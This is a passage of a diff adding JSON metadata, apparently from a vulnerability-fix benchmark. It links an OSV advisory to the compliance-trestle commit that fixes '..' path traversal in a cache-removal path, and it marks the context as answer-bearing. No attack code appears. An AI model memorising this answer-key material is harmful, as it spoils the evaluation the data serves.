+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-g3vg-vx23-3858",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "89f4e53d159e8ff901da4d7c3b51c9556bd32ec0",
+      "authored_at": "2026-05-18T06:50:55-04:00",
+      "committed_at": "2026-05-18T06:50:55-04:00",
+      "message": "Merge commit from fork\n\n* fix: write security against .. in remove cache path\nSigned-off-by: degenaro <<email>>\n\n* fix: improve test coverage to 100% for security.py\n\nSigned-off-by: degenaro <<email>>\n\n---------\n\nSigned-off-by: degenaro <<email>>",
+      "url": "https://github.com/oscal-compass/compliance-trestle/commit/89f4e53d159e8ff901da4d7c3b51c9556bd32ec0"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T21:02:33+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
